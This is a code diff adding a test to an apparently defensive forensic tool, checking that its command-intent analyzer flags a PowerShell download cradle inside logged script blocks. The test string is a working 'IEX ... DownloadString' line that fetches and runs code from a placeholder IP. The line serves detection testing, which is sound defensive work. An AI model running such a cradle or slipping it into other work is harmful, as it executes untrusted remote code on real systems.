@@ -232,6 +232,17 @@ class TestEncryption:
         assert ev.file_scan["repeated_files"][0]["first_created"] == self.NOTE["first_created"]   # the original is untouched
 
 
+def test_script_blocks_are_read_whole_when_they_are_commands_not_libraries():
+    from afa.tools import analyze_command_intent
+    cradle = "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a')"
+
+    def hits(text):
+        ev = Evidence(events=[{**run(text, eid=4104), "detail": "ScriptBlock: " + text[:400]}])
+        return [i for i in analyze_command_intent(ev)["items"] if "download_cradle" in i["intent"]]
+    assert hits("$a = 1\n" * 100 + cradle)                    # past the 400-character summary
+    assert not hits("$a = 1\n" * 900 + cradle)                # library-sized: only its start is read
+
+
 class TestWorkOrder:
     def test_the_sample_order_and_its_reasons(self):
         r = correlate_case(CASE_DIR)["host_ranking"]
